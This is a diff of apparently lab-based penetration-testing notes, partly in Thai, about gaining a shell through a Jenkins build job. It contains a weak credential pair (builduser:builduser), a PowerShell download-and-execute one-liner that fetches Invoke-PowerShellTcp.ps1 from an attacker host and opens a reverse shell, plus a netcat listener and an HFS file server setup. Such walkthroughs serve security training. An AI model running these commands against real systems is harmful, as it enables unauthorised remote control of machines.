@@ -35,10 +35,19 @@ Try to login builduser:builduser and It's work
 ```powershell
 powershell.exe iex (iwr http://172.16.100.68/Invoke-PowerShellTcp.ps1 -UseBasicParsing);Power -Reverse -IPAddress 172.16.100.68 -Port 8888
 ```
-![[Pasted image 20260823173707.png]]
+![[Pasted image 20260823174022.png]]
 
 เปิด listening รอ revshell
 ```powershell 
 .\nc64.exe -lvnp 8888
 ```
 ![[Pasted image 20260823173834.png]]
+
+เปิด Web server เพื่อให้ jenkins มาดึงไฟล์ ใช้ hfs.exe
+```powershell
+.\hfs.exe
+```
+![[Pasted image 20260823174302.png]]
+
+สั่ง Build แล้วเข้าไปดู output
+![[Pasted image 20260823174446.png]]
